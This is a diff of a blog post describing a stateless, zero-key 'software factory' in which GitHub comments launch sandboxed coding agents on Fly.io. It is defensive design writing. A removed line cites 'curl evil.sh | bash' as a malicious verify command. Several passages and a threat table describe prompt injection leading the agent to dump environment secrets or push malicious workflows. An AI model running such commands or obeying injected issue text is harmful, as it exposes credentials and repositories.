@@ -1,173 +1,176 @@
 ---
-title: "Building a Zero-Key, Stateless Software Factory on Fly.io and GitHub (From v1 on Paper to Production)"
+title: "Blueprint: Building a Zero-Key, Stateless Software Factory on Fly.io and GitHub"
 layout: post
 published: true
 ---
 
 There is an old rule in systems engineering that I keep relearning the hard way: **the best way to make a system reliable is to delete half of its moving parts before you write a single line of code.**
 
-Over the past few months, I've been thinking about what a small, self-hosted *software factory* looks like for a solo developer or a small open-source team. Not a sprawling enterprise platform with Kubernetes clusters, Redis queues, Postgres instances, and a $200/month baseline bill — just a clean, inspectable setup where you can comment `/factory fix the flaky date test` on a GitHub issue, watch an isolated coding agent spin up, run your test suite, push a branch, and open a PR for human review.
+Over the past few months, I wanted to build a small, self-hosted *software factory* for a solo developer or a small open-source team. Not a sprawling enterprise platform with Kubernetes clusters, Redis queues, Postgres instances, and a $200/month baseline bill — just a clean, inspectable blueprint where you can comment `/factory fix the flaky date test` on a GitHub issue, watch an isolated coding agent spin up, run your test suite, push a branch, and open a PR for human review.
 
-And when nobody is using it? **It should cost ~$0/month.**
+And when nobody is using it? **It should cost effectively $0/month.**
 
-In this post, I want to walk you through the entire journey: where the initial **v1** design cracked when I pressure-tested it, how **v2** stripped out every last bit of disk state and secret sprawl, the subtle engineering tricks that actually make a stateless gateway work in practice, and — my favorite part — the **three real-world bugs we hit today** when deploying it to Fly.io and running it live against a real Python repo.
+This post is the complete architectural blueprint of what we designed, built, and deployed. We'll walk through how **v1** cracked when I pressure-tested it on paper, how **v2** stripped out every last bit of disk state and secret sprawl, the cryptographic tricks that make a 100% stateless gateway work in practice, and the **three real-world production bugs** we caught the moment we pointed it at a real Python repository.
 
-Grab a coffee. Let's dig in.
-
----
-
-## Why Build Your Own Software Factory?
-
-Hosted coding agents are great, right up until you want to know:
-- *Where does my code actually run?*
-- *Which exact permissions does the agent have on my repository?*
-- *Can a stranger who opens a malicious issue trick the agent into leaking my API keys or modifying `.github/workflows`?*
-- *Why am I paying a flat monthly subscription when I only run a few tasks a week?*
-
-When you own the infrastructure, those questions stop being mysteries and become invariants you can enforce in code. My constraints from day one were simple:
-
-1. **GitHub is the source of truth.** Every task is a GitHub issue. Every change lands on a branch (`factory/issue-<n>`) and goes through a normal Pull Request with CI and human review.
-2. **Zero long-lived secrets inside the sandbox.** If an untrusted issue prompt-injects the agent into running `env` or `cat ~/.config/...`, it must find *nothing* worth stealing.
-3. **No database, no volumes, no Terraform.** If I have to babysit migrations or disk backups for a weekend tool, I won't use it.
-4. **Pay only when working.** Idle infrastructure should auto-suspend to effectively $0.
+Grab a coffee. Let's walk through the blueprint.
 
 ---
 
-## v1 on Paper — and Where It Cracked
+## 1. Design Goals & Non-Negotiable Constraints
 
-My first design (v1) looked tidy on a whiteboard: a GitHub App, a Fly.io gateway app with a tiny SQLite database on a Fly volume, Slack Socket Mode for chat, and ephemeral Fly Machines running OpenCode with an OpenRouter key provisioned per user.
+Hosted coding agents are convenient, right up until you want clear answers to a few uncomfortable questions:
+- *Where does my code actually run, and what else shares that filesystem?*
+- *Which exact GitHub permissions does the agent hold?*
+- *If a stranger opens a malicious issue with a prompt injection, what is the worst-case blast radius?*
+- *Why am I paying a flat monthly fee when I only run a handful of tasks a week?*
 
-Then I actually sat down and tried to break it. Five cracks showed up immediately:
+When you own the infrastructure, those questions turn into concrete invariants you can enforce at the network boundary:
 
-1. **LLM keys inside sandboxes were a ticking time bomb.** In v1, the gateway used an OpenRouter management key to provision per-user keys and pass them into sandboxes. That meant a prompt-injected shell command inside a sandbox could read the key, bypass model allowlists, or keep using it outside the factory. Worse, because sandboxes use `auto_destroy`, key lifecycle management got messy fast.
-2. **SQLite + a Fly volume made the gateway stateful for no good reason.** The only things living in SQLite were Slack thread-to-issue mappings and a handful of metadata pointers. Carrying a persistent volume for that meant slower deploys, single-region lock-in, and state that could drift from reality.
-3. **Slack Socket Mode killed auto-suspend.** Socket Mode holds an outbound WebSocket open 24/7, which means Fly can never auto-suspend the gateway. Meanwhile, the gateway *already* had a public HTTPS endpoint for GitHub webhooks!
-4. **One sandbox per user (shared across repos) caused collisions.** If the same developer worked on two repos, `/work/<issue>` could collide, private and public clones shared a filesystem, and minting a repo-scoped Git token got ambiguous.
-5. **Gateway-side idle timers leaked sandboxes.** Keeping a `setTimeout` in gateway memory to stop idle sandboxes falls apart the moment the gateway redeploys or auto-suspends.
-
-Every single one of those five problems had a cleaner, simpler fix. That became **v2**.
+1. **GitHub is the single source of truth.** Every task lives in a GitHub issue. Every code change lands on `factory/issue-<n>` and goes through a standard Pull Request with CI and human review.
+2. **Zero long-lived secrets inside sandboxes.** If a prompt-injected shell command runs `env` or inspects `~/.config/`, it must find *zero* LLM API keys, *zero* GitHub App keys, and *zero* Fly deploy tokens.
+3. **No database, no volumes, no Terraform.** State lives where it already belongs (Fly Machine metadata, Git branches, OpenCode session directories). Zero migrations, zero disk backups.
+4. **Pay strictly for active compute.** Idle infrastructure auto-suspends to ~$0/month.
 
 ---
 
-## v2: The 100% Stateless, Zero-Key Architecture
+## 2. The Evolution: From v1 on Paper to v2 in Production
 
-Here is the architecture that is actually running in production today:
+My first architecture (v1) looked tidy on a whiteboard: a GitHub App, a Fly.io gateway with a tiny SQLite database on a Fly volume, Slack Socket Mode for chat, and ephemeral Fly Machines running OpenCode with per-user OpenRouter keys provisioned via an OpenRouter management key.
 
-```
-GitHub (issue_comment, pull_request_review_comment)
-   │  HTTPS webhook (HMAC-SHA256)
-   ▼
-┌──────────────────────────────────────────────────────────┐
-│  Fly.io: bruno-factory-gateway (100% STATELESS)          │
-│  • shared-cpu-1x, 512MB, NO volume, auto_stop = suspend  │
-│  • Immediate 202 Accepted + :eyes: reaction              │
-│  • Per-issue async lock (no concurrent turn races)       │
-│  • Reads .github/factory.yml strictly from default_branch│
-│  • POST /git-token  → 1h contents:write token (1:1 repo) │
-│  • ALL  /llm/*      → reverse proxy (ALLOWED_MODELS +    │
-│                       rate limits + gateway API keys)    │
-└──────────────┬─────────────────────────▲─────────────────┘
-               │ Fly 6PN (private IPv6)  │ 6PN: /git-token, /llm/*
-               ▼                         │
-┌──────────────────────────────────────────────────────────┐
-│  Fly.io: bruno-factory-sandbox (1 per user × repo)       │
-│  • performance-2x, 4GB, NO public IP, auto_destroy=true  │
-│  • ZERO LLM API keys in env or disk                      │
-│  • In-sandbox 30m idle watchdog + 8h hard cap            │
-│  • opencode serve + blobless clone /work/owner/repo/num  │
-└──────────────────────────────────────────────────────────┘
-```
+Then I sat down and tried to break it. Five concrete failure modes showed up immediately:
 
-Let's unpack the four design decisions that give this architecture its backbone.
+| Problem in v1 | Why it broke | How v2 fixes it |
+| :--- | :--- | :--- |
+| **OpenRouter keys passed into sandboxes** | Prompt injection could exfiltrate the key or bypass model allowlists; `auto_destroy` complicated key lifecycle | **Gateway `/llm/*` reverse proxy:** Sandboxes hold zero LLM keys; `ALLOWED_MODELS` and rate limits are enforced at the network boundary |
+| **SQLite + Fly volume on gateway** | Disk state slowed deploys and created single-region state drift just to store thread mappings | **100% stateless gateway:** Zero database, zero volumes; Slack stores `owner/repo#issue` in message metadata, and sandbox credentials are HMAC-derived |
+| **Slack Socket Mode** | Persistent outbound WebSocket prevented Fly from auto-suspending the gateway | **Slack HTTP Events API:** Pure HTTP webhooks allow `auto_stop_machines = "suspend"` (~$0 idle) |
+| **One sandbox per user (multi-repo)** | `/work/<issue>` collided across repos; private/public clones shared a disk; `/git-token` couldn't scope 1:1 | **One sandbox per `(user, repo)`:** Clean isolation, 1:1 repo token binding, clean `/factory stop` |
+| **Gateway-memory idle timers** | Redeploying or suspending the gateway wiped `setTimeout` handles and leaked running sandboxes | **In-sandbox 30m idle watchdog + 8h hard cap:** Sandboxes self-exit cleanly and trigger Fly `auto_destroy` regardless of gateway uptime |
 
-### 1. The `/llm/*` Reverse Proxy (Zero Keys in Sandboxes)
+Every single fix *removed* complexity while *tightening* the security boundary. That's usually the sign you're heading in the right direction.
 
-Instead of giving a sandbox an OpenRouter or OpenCode Zen key, `opencode.json` inside the sandbox points both providers back at the gateway over Fly's private 6PN network:
+---
 
-```json
-{
-  "provider": {
-    "opencode": {
-      "options": {
-        "baseURL": "{env:GATEWAY_INTERNAL_URL}/llm/zen",
-        "apiKey": "{env:FACTORY_NONCE}"
-      }
-    },
-    "openrouter": {
-      "options": {
-        "baseURL": "{env:GATEWAY_INTERNAL_URL}/llm/openrouter",
-        "apiKey": "{env:FACTORY_NONCE}"
-      }
-    }
-  }
-}
-```
+## 3. High-Level System Architecture
 
-Every LLM call flows through `bruno-factory-gateway.internal:8080/llm/*`. On every request, the gateway:
-1. Validates `FACTORY_NONCE`.
-2. Inspects the JSON body's `model` field and **rejects anything outside `ALLOWED_MODELS` with `403 Forbidden`** — enforced at the network boundary, not just in a command parser.
-3. Enforces per-user RPM and daily request guardrails.
-4. Strips the nonce, injects the gateway-held `OPENROUTER_API_KEY`, and streams the upstream response (including SSE) straight back to OpenCode.
+At a high level, the entire factory consists of **two Fly.io apps** (`factory-gateway` and `factory-sandbox`), **one GitHub App**, and **your model providers** (OpenRouter and/or OpenCode Zen).
 
-If an agent gets prompt-injected tomorrow, it can neither steal an API key nor silently upgrade itself to an expensive frontier model.
+![System architecture and network boundaries]({{site.baseurl}}/images/factory-architecture.svg)
 
-### 2. The Default-Branch Invariant
+Look at the network boundaries in the diagram above — colour marks the role of each layer:
+- **Blue (Input Channels):** GitHub webhooks (`issue_comment` and inline `pull_request_review_comment`), plus optional stateless Slack (HTTP Events API) and Email (Postmark) adapters.
+- **Terracotta (Your Fly.io Org):** Only `factory-gateway` has a public HTTPS endpoint. `factory-sandbox` has **no public IP** — all communication between the gateway and sandboxes happens exclusively over **Fly 6PN** (Fly's private IPv6 WireGuard mesh).
+- **Teal (Model Providers):** Sandboxes never talk to OpenRouter or OpenCode Zen directly. Every model request routes back through the gateway's `/llm/*` proxy over 6PN.
 
-Onboarding a repo takes one file: `.github/factory.yml` on the repository's **default branch**:
+### Component Reference Blueprint
+
+| Component | Runs as | Responsibilities | Can reach |
+| :--- | :--- | :--- | :--- |
+| **GitHub App (`factory`)** | Installed only on your account/org | Sends `issue_comment` & `pull_request_review_comment` webhooks; mints 1-hour installation tokens (`Workflows: disabled`) | Gateway's `/webhook/github` |
+| **Gateway (`factory-gateway`)** | 1 Fly Machine (`shared-cpu-1x`, 512 MB), **no volume**, `auto_stop_machines = "suspend"` | Webhook signature verification, immediate `202` + `:eyes:` ack, per-issue lock, default-branch `factory.yml` auth, sandbox lifecycle, `/git-token`, `/llm/*` reverse proxy, PR creation | GitHub API, Fly Machines API, OpenRouter, OpenCode Zen, sandboxes over 6PN |
+| **Sandbox (`factory-sandbox`)** | **No public IP**; 1 ephemeral Fly Machine per `(user, repo)`, `performance-2x` (4 GB), `auto_destroy = true` | Runs `opencode serve` behind a 30m idle / 8h hard-cap watchdog; blobless clones in `/work/<owner>/<repo>/<issue>` | Gateway over 6PN (`/git-token`, `/llm/*`), GitHub over HTTPS |
+| **Fly Registry** | `registry.fly.io/factory-sandbox:latest` | Holds the non-root sandbox image (OpenCode, `git`, Node, Python + `uv`, `ripgrep`, watchdog) | — |
+
+---
+
+## 4. The Stateless Trust & Credential Boundary
+
+The hardest part of going **100% stateless** isn't dropping SQLite — it's answering this question:
+
+> *If the gateway has no database and auto-suspends (or redeploys) while a sandbox is still warm, how does it remember which `FACTORY_NONCE` maps to which repo, or what `OPENCODE_SERVER_PASSWORD` that warm sandbox expects?*
+
+If you keep those in an in-memory `Map`, the very first gateway restart or suspend breaks every running sandbox. Instead, we solve it purely with HMAC cryptography:
+
+![Stateless trust and credential boundary]({{site.baseurl}}/images/factory-security-boundary.svg)
+
+Here is how the two capabilities work with **zero disk state**:
+
+1. **`FACTORY_NONCE` is a compact, HMAC-signed capability token:**
+   ```
+   base64url({ sid, u, r: "owner/repo", i: installationId, exp }) + "." + HMAC_SHA256(FACTORY_SIGNING_SECRET)
+   ```
+   When a sandbox calls `POST /git-token` or `ALL /llm/*` over 6PN, the gateway verifies the HMAC signature and expiry statelessly in microseconds. `/git-token` reads `r: "owner/repo"` directly from the verified token and mints a 1-hour GitHub installation token scoped strictly to that single repository with `contents: write` only.
+
+2. **`OPENCODE_SERVER_PASSWORD` is derived deterministically:**
+   When booting a sandbox, the gateway generates a random non-secret `factory_sandbox_id` (`sid`) and stores `{ factory_user, factory_repo, factory_sandbox_id }` in Fly Machine metadata. The sandbox's Basic Auth password is never stored in metadata — it is derived via:
+   ```ts
+   HMAC_SHA256(FACTORY_SIGNING_SECRET, `opencode-server-password:v1:${sandboxId}`)
+   ```
+   When the gateway wakes from suspend or comes back from a redeploy, it queries the Fly Machines API, finds the warm machine for `(user, repo)`, recomputes the exact password in a microsecond, and reconnects over 6PN without missing a beat.
+
+### Identity & Secrets Matrix
+
+| Credential | Stored in | Readable by | Lifetime / Scope |
+| :--- | :--- | :--- | :--- |
+| GitHub App private key & webhook secret | Fly secrets (`factory-gateway`) | Gateway only | Until rotated in GitHub |
+| `FACTORY_SIGNING_SECRET` (HMAC master key) | Fly secrets (`factory-gateway`) | Gateway only | Until rotated |
+| `FLY_API_TOKEN` | Fly secrets (`factory-gateway`) | Gateway only | Scoped strictly to `factory-sandbox` app |
+| `OPENROUTER_API_KEY` | Fly secrets (`factory-gateway`) | Gateway only | Spend-capped in OpenRouter |
+| `FACTORY_NONCE` | Sandbox Machine env | That sandbox & gateway | 8h cap; valid only over 6PN |
+| Repo Git token (`contents: write`) | Nowhere (returned to git credential helper) | Sandbox (per git op) | 1 hour, 1 repo, no `workflows: write` |
+
+---
+
+## 5. Onboarding Repos: The Default-Branch Invariant
+
+Onboarding a new repository takes zero changes to the factory itself. You install the GitHub App on the repo and commit `.github/factory.yml` to the **default branch**:
 
 ```yaml
+# .github/factory.yml on the repo's default branch
 users:
-  - github: bruno-oliveira
+  - github: alice
+  - github: bob
 model: openrouter/deepseek/deepseek-v4.1-flash
 verify: uv run --extra test pytest
 ```
 
-Notice what's in there: who is allowed to trigger the factory (`users:`), and what shell command runs before a PR is opened (`verify:`).
+Notice the two security-sensitive fields: `users:` (who can trigger work) and `verify:` (a shell command executed before opening a PR).
 
-If the gateway ever read that file from a PR branch, a stranger could open a PR adding themselves to `users:` or stuffing `curl evil.sh | bash` into `verify:`. So the gateway enforces a hard invariant: **`.github/factory.yml` is always fetched via the GitHub API with `ref: default_branch`**, and the commenter must *both* be listed in `users:` *and* have `write`/`admin` permission on the repository.
-
-On top of that, the GitHub App is configured with **`Workflows: No access`**, so even a compromised sandbox with a 1-hour `contents: write` token can never touch `.github/workflows/*` or push to a protected `main` branch.
-
-### 3. One Sandbox per `(user, repo)` + Stateless Credential Derivation
-
-Here is a subtle problem you only notice when you actually implement a stateless gateway:
-
-> *If the gateway has no database and auto-suspends between requests (or gets redeployed mid-session), how does it remember which `FACTORY_NONCE` belongs to which repo, or what `OPENCODE_SERVER_PASSWORD` a warm sandbox is expecting?*
-
-If you store those in an in-memory `Map`, the first gateway restart breaks every running sandbox.
-
-The fix turned out to be delightfully clean — pure cryptography, zero disk state:
-
-- **`FACTORY_NONCE` is a compact HMAC-signed token** containing `{ sid, u, r, i, exp }` (sandbox ID, user, single `"owner/repo"`, installation ID, expiration) signed with a gateway-only `FACTORY_SIGNING_SECRET`. Both `/git-token` and `/llm/*` verify it statelessly in microseconds. Even if the gateway cold-starts or redeploys, `/git-token` still knows the exact 1:1 repo bound to that sandbox.
-- **`OPENCODE_SERVER_PASSWORD` is derived deterministically** via `HMAC-SHA256(FACTORY_SIGNING_SECRET, "opencode-server-password:v1:" + sandboxId)`. Only the non-secret random `factory_sandbox_id` is stored in Fly Machine metadata alongside `factory_user` and `factory_repo`. When the gateway wakes up after a redeploy, it queries the Fly Machines API, finds the warm machine for `(user, repo)`, recomputes the exact Basic Auth password, and reconnects seamlessly.
-
-We actually tested this live today: we redeployed `bruno-factory-gateway` while a sandbox was warm in `ams`, posted a follow-up comment on GitHub, and the fresh gateway reconnected to the warm sandbox and reused the existing OpenCode session in **3 seconds flat**.
-
-### 4. The In-Sandbox Watchdog & Deterministic Git Prep
-
-Rather than trusting the gateway to remember to shut down sandboxes, each sandbox runs a tiny, zero-dependency Node.js supervisor (`idle-watchdog.mjs`) on `[::]:4096` (IPv6 dual-stack for Fly 6PN) in front of `opencode serve` on `127.0.0.1:4097`.
-
-That gives us three things for free:
-1. **Accurate idle tracking:** It counts in-flight HTTP requests, so a 10-minute test run will never be killed mid-turn. Once 30 minutes pass with zero activity (or at the 8-hour hard cap), the process exits `0`, and Fly's `auto_destroy: true` immediately destroys the machine ($0 stopped-rootfs cost). And if you don't want to wait 30 minutes, `/factory stop` destroys it on the spot.
-2. **Deterministic workspace prep (`POST /_factory/prepare`):** Instead of burning LLM tokens asking the agent to `git clone`, the gateway calls `/_factory/prepare` directly. It runs a strict, input-validated blobless clone (`git clone --filter=blob:none`) into `/work/<owner>/<repo>/<issue>` and checks out `factory/issue-<n>`, pulling short-lived 1-hour credentials via `/git-token`.
-3. **Deterministic verification (`POST /_factory/verify`):** On `/factory open PR`, the gateway runs the default-branch `verify:` command, pushes the branch, and opens the PR itself with `Closes #<n>` and a `Co-authored-by` trailer.
+To prevent a malicious PR from tampering with either field, the gateway enforces the **default-branch invariant**: on every single webhook, `.github/factory.yml` is fetched via the GitHub API with `ref: default_branch` — never from a PR or topic branch. On top of that, the gateway verifies that the GitHub commenter has `write` or `admin` collaborator permission on the repository.
 
 ---
 
-## Battle-Testing It Live: The 3 Real-World Bugs We Hit Today
+## 6. End-to-End Request Lifecycle (20 Steps, 4 Phases)
 
-Architecture diagrams always work on paper. Reality is where the real lessons live.
+Let's trace what happens from the second a developer comments `/factory fix the flaky date test` on issue `#42` to the moment the PR is merged and the sandbox cleans itself up:
 
-After writing a 15-test Vitest suite covering webhook signatures, nonce expiry, per-issue locks, `ALLOWED_MODELS` enforcement, rate limits, and inline PR review comments, we deployed both apps to Fly.io (`ams`) and pointed the GitHub App at one of my real Python repositories (`RunCoach`).
+![End-to-end 20-step request lifecycle]({{site.baseurl}}/images/factory-sequence.svg)
 
-Almost everything worked on the very first try — the auto-suspended gateway woke up in **618ms**, verified the webhook, reacted with `:eyes:`, booted a `performance-2x` 6PN sandbox in `ams`, minted a 1-hour Git token, and blobless-cloned `RunCoach` into `/work/bruno-oliveira/RunCoach/123`.
+A few implementation details worth highlighting in that flow:
 
-And then we hit **three real-world gotchas** that you only discover by actually shipping:
+### Immediate `202 Accepted` + Per-Issue Lock
+GitHub webhooks time out after 10 seconds, while booting a sandbox and running an agent turn takes much longer. The gateway verifies `X-Hub-Signature-256` with `crypto.timingSafeEqual`, immediately returns **`202 Accepted`**, posts a `:eyes:` reaction on the comment for instant human feedback, and dispatches the actual work asynchronously under a per-issue async mutex (`owner/repo#42`) so rapid follow-up comments serialize cleanly instead of clobbering git state.
 
-### Gotcha #1: Fly's `FlyV1` Macaroon Tokens Don't Want `Bearer `
-To follow least privilege, we minted a Fly token scoped *strictly* to the sandbox app (`fly tokens create deploy -a bruno-factory-sandbox`). Unlike legacy `fo1_...` tokens, `fly tokens create` returns a macaroon token starting with `FlyV1 fm2_...`.
+### The In-Sandbox 6PN Supervisor (`idle-watchdog.mjs`)
+Inside `factory-sandbox`, a tiny zero-dependency Node.js proxy listens on `[::]:4096` (dual-stack IPv6 for Fly 6PN) and forwards OpenCode API traffic to `opencode serve` on `127.0.0.1:4097`. Putting this thin supervisor in front of OpenCode gives us three huge wins:
+1. **In-flight-aware idle tracking:** It counts active HTTP requests, so a 10-minute test suite never gets killed mid-turn. Once 30 minutes pass with zero activity (or at the 8-hour hard cap), it gracefully stops `opencode` and exits `0` → Fly's `auto_destroy` immediately removes the machine.
+2. **Deterministic workspace prep (`POST /_factory/prepare`):** Instead of burning LLM tokens asking the agent to clone the repo, the gateway calls `/_factory/prepare`, which runs a strict, regex-validated `git clone --filter=blob:none` into `/work/<owner>/<repo>/<issue>` and checks out `factory/issue-<n>`.
+3. **Deterministic verification (`POST /_factory/verify`):** On `/factory open PR`, the gateway executes the default-branch `verify:` command, pushes `HEAD`, and opens the PR itself via the GitHub App token (`Closes #<n>`, requester attribution, `Co-authored-by` trailer).
 
-If you blindly send `Authorization: Bearer ${token}` to `https://api.machines.dev/v1`, Fly rejects it. `FlyV1` tokens must be sent as `Authorization: FlyV1 ...` directly. Catching that upfront saved us a painful 401 debugging session:
+### Supported Commands
+
+| Command | Effect |
+| :--- | :--- |
+| `/factory <task>` | Start or continue work on an issue, PR conversation, or **inline PR review comment** (automatically includes file path, line number, and `diff_hunk`) |
+| `/factory open PR` | Run default-branch `verify:` command, push `factory/issue-<n>`, and open (or update) the Pull Request |
+| `/factory model <id>` | Switch the model for this issue (validated against `ALLOWED_MODELS` in both the command handler and `/llm/*` proxy) |
+| `/factory stop` | Immediately stop and destroy your `(user, repo)` sandbox without waiting for the 30m idle timer |
+| `/factory help` | Print available commands and allowed models |
+
+---
+
+## 7. Battle-Testing It Live: 3 Production Gotchas We Caught
+
+After writing a 15-test Vitest suite covering webhook signatures, nonce expiry, per-issue locks, `/git-token`, `/llm/*` model enforcement, rate limiting, and inline PR review comments, we deployed both apps to Fly.io and ran our first live test against a real Python repo.
+
+Almost everything clicked on the first run — the suspended gateway woke in **618ms**, reacted with `:eyes:`, booted a 6PN sandbox, minted a 1-hour repo token, and blobless-cloned the repository.
+
+Then reality gave us **three classic infrastructure lessons** you only learn by shipping:
+
+### Gotcha #1: Fly's `FlyV1` Macaroon Tokens Reject `Bearer `
+To enforce least privilege, we minted a Fly token scoped *only* to the sandbox app (`fly tokens create deploy -a factory-sandbox`). Unlike older `fo1_...` tokens, `fly tokens create` returns a macaroon starting with `FlyV1 fm2_...`.
+
+Sending `Authorization: Bearer FlyV1 ...` to `api.machines.dev` fails with `401`. `FlyV1` tokens expect `Authorization: FlyV1 ...` directly:
 
 ```ts
 const authHeader = this.config.flyApiToken.startsWith('FlyV1 ')
@@ -175,71 +178,72 @@ const authHeader = this.config.flyApiToken.startsWith('FlyV1 ')
   : `Bearer ${this.config.flyApiToken}`;
 ```
 
-### Gotcha #2: Shared Egress IPs and OpenCode Zen's Free Tier
-On our very first live issue comment, the sandbox booted, cloned the repo, and called OpenCode Zen (`opencode/big-pickle`) through `/llm/zen`. OpenCode's log immediately showed:
+### Gotcha #2: Shared Cloud Egress IPs & Free-Tier Rate Limits
+On our first live turn, the sandbox routed through `/llm/zen` to OpenCode Zen's anonymous free tier and immediately hit an IP-level free usage limit from Fly's shared egress IP.
 
-```
-AI_APICallError: Free usage limit reached. Free models work in OpenCode (https://opencode.ai); subscribe to OpenCode Go to keep going
-```
-
-Because Fly's shared egress IPs are shared with other workloads, anonymous `public` free-tier access can hit IP-level limits quickly. Since our gateway already held my spend-capped `OPENROUTER_API_KEY`, switching `.github/factory.yml` to `openrouter/deepseek/deepseek-v4.1-flash` (1M context window, fast, pennies per run) routed cleanly through `/llm/openrouter` with zero sandbox changes required.
+Because our gateway already held a spend-capped `OPENROUTER_API_KEY`, switching `.github/factory.yml` to `openrouter/deepseek/deepseek-v4.1-flash` routed straight through `/llm/openrouter` with zero sandbox rebuilds.
 
 ### Gotcha #3: OpenCode's Hours-Long `retry` Backoff Loop
-This was the best catch of the whole day.
+This was the sharpest catch of the entire build. After switching models and commenting again on the same issue, the gateway logged `sendPrompt ... reused=true` — and then sat completely silent.
 
-After switching the model to DeepSeek V4.1 Flash and posting a new `/factory` comment on the same issue, the gateway logged `sendPrompt ... reused=true` — and then sat silently. No LLM call hit `/llm/openrouter`.
-
-Querying `GET /session/status` inside the sandbox revealed the culprit immediately:
+Inspecting `GET /session/status` inside the sandbox revealed why:
 
 ```json
 {
-  "ses_ddcf9411affelocmKR5cF5hFeg": {
+  "ses_example123": {
     "type": "retry",
     "attempt": 1,
-    "message": "Free usage exceeded, subscribe to Go",
+    "message": "Free usage exceeded",
     "next": 1795910400803
   }
 }
 ```
 
-When the *first* turn hit the free-tier quota error, OpenCode put that session into an automatic `retry` state scheduled **hours in the future**, which queued any new prompt sent to the same session behind the dead retry!
+When the *first* turn hit the upstream quota error, OpenCode placed that session into an automatic `retry` state scheduled **hours in the future**, blocking every subsequent message sent to the same session!
 
-The fix took 15 lines in `gateway/src/sandbox-client.ts`: right before `sendPrompt`, check `GET /session/status`, and if the reused session is stuck in `type === "retry"`, call `POST /session/{id}/abort` to clear the stale backoff loop first. We also updated our response parser to surface `info.error` directly as a GitHub comment instead of swallowing upstream model errors.
+The permanent fix was 15 lines in our sandbox client: before calling `POST /session/{id}/message`, check `GET /session/status` — if the reused session is stuck in `type === "retry"`, call `POST /session/{id}/abort` first to clear the stale backoff loop. We also updated our response parser to surface `info.error` directly as a GitHub comment instead of silently swallowing upstream model errors.
 
-On the very next comment:
-```
-[orchestrator] start issue=bruno-oliveira/RunCoach#123 user=bruno-oliveira cmd=task
-[orchestrator] ensureSandbox issue=bruno-oliveira/RunCoach#123 model=openrouter/deepseek/deepseek-v4.1-flash
-[orchestrator] prepareWorkspace issue=bruno-oliveira/RunCoach#123 ip=fdaa:3:56fc:a7b:19e:513d:c6d4:2
-[orchestrator] findOrCreateSession issue=bruno-oliveira/RunCoach#123 workdir=/work/bruno-oliveira/RunCoach/123
-[orchestrator] sendPrompt issue=bruno-oliveira/RunCoach#123 session=ses_ddcf9411affelocmKR5cF5hFeg reused=true model=openrouter/deepseek/deepseek-v4.1-flash
-[llm-proxy] user=bruno-oliveira repo=bruno-oliveira/RunCoach provider=openrouter path=/chat/completions status=200
-[llm-proxy] user=bruno-oliveira repo=bruno-oliveira/RunCoach provider=openrouter path=/chat/completions status=200
-[llm-proxy] user=bruno-oliveira repo=bruno-oliveira/RunCoach provider=openrouter path=/chat/completions status=200
-[orchestrator] reply issue=bruno-oliveira/RunCoach#123 chars=3650
-```
-
-Three proxied OpenRouter calls, zero keys inside the sandbox, warm session reused across a gateway redeploy, and a clean 3,650-character walkthrough of `RunCoach` posted straight onto GitHub issue #123.
+On the very next comment, the gateway reconnected to the warm sandbox across a fresh redeploy, proxied three `200 OK` OpenRouter calls through `/llm/openrouter`, and posted a complete, 3,650-character analysis of the repository straight back onto the GitHub issue.
 
 ---
 
-## What It Costs & What's Next
+## 8. Threat Model & Mitigations
 
-Because Fly bills machines per second while running:
-- **`bruno-factory-gateway`** (`shared-cpu-1x`, 512 MB, no volume, `auto_stop_machines = "suspend"`) wakes in ~600ms on a webhook and suspends after a few minutes of idle: **~$0/month at rest**.
-- **`bruno-factory-sandbox`** (`performance-2x`, 4 GB, `auto_destroy = true`) costs roughly **~$0.09/hour** *only while actively running*, then destroys itself after 30 minutes idle (or immediately on `/factory stop`).
-- At 2 hours/day across a working month, you're looking at roughly **$4/month** in compute.
+Because public repositories allow *anyone* on the internet to write issue or PR text, **prompt injection** is the #1 threat to design around:
 
-From here, the architecture is intentionally modular so we can layer on features without adding a database:
-1. **Slack HTTP Events API (`POST /webhook/slack`):** Same stateless philosophy — store `owner/repo#issue` in Slack's native message `metadata` on the bot's first thread reply, so no thread-mapping table is needed.
-2. **Optional Git HTTP smart proxy:** If you want *zero* GitHub tokens ever touching the sandbox (even 1-hour repo-scoped ones), replace `/git-token` with a tiny Git HTTP proxy on the gateway that injects the token in transit and rejects pushes to any ref other than `refs/heads/factory/issue-<n>`.
+| Risk | Mitigation |
+| :--- | :--- |
+| **Stranger triggers the factory** | Only users listed in default-branch `.github/factory.yml` *with repo write access* are served; GitHub App installs only on your account |
+| **PR tampers with `users:` or `verify:`** | Gateway always reads `.github/factory.yml` from `ref: default_branch` |
+| **Cross-repo data leak** | One sandbox per `(user, repo)` isolates filesystems and binds `/git-token` 1:1 to a single repo |
+| **Agent exfiltrates LLM key or calls expensive models** | Zero LLM keys in sandbox; `/llm/*` proxy enforces `ALLOWED_MODELS` and per-user rate limits at the network boundary |
+| **Prompt injection pushes malicious code or CI workflows** | Repo token is 1-hour `contents: write` on 1 repo; `workflows: write` is disabled; default branch is protected; gateway (not agent) opens PRs |
+| **Gateway restart leaks sandboxes** | In-sandbox 30m idle watchdog + 8h hard cap guarantees `auto_destroy` independent of gateway uptime |
+| **Free models log prompts** | Use free tiers only on public open-source repos; route private repos to paid models with zero-retention policies |
+
+---
+
+## 9. Sizing, Cost & What's Next
+
+Fly.io bills machines per second while running:
+
+| Component | Sizing | Approximate Cost |
+| :--- | :--- | :--- |
+| **Gateway (`factory-gateway`)** | `shared-cpu-1x`, 512 MB, no volume, `auto_stop_machines = "suspend"` | **~$0/month idle**; pennies at light use |
+| **Sandbox (`factory-sandbox`), active** | `performance-2x`, 4 GB (builds & test suites need real CPU) | **~$0.09 / hour** while running |
+| **Sandbox, after 30m idle or `/factory stop`** | Destroyed via `auto_destroy` (no stopped-rootfs charge) | **$0** |
+| **Typical solo usage (2h/day, 22 days)** | 44 sandbox hours | **~$4 / month total** |
+
+From this foundation, the next incremental pieces fit in without adding any new infrastructure:
+- **Slack HTTP Events API (`POST /webhook/slack`):** Stateless thread mapping via Slack message `metadata` on the bot's first reply.
+- **Optional Git HTTP smart proxy:** Replace `/git-token` with a thin 6PN Git HTTP proxy on the gateway that injects the GitHub token in transit and rejects pushes to any ref other than `refs/heads/factory/issue-<n>` — bringing GitHub tokens inside the sandbox all the way down to zero as well.
 
 ---
 
 ## Closing Thought
 
-Infrastructure is the quiet backbone of every good software system. When I started designing this factory, my instinct was the usual developer reflex: *add a small database, add a persistent volume, add a background worker, add a key-provisioning service.*
+Infrastructure is the quiet backbone of every good software system. When I started designing this factory, my instinct was the usual developer reflex: *spin up a small database, attach a volume, add a background worker, build a key-provisioning service.*
 
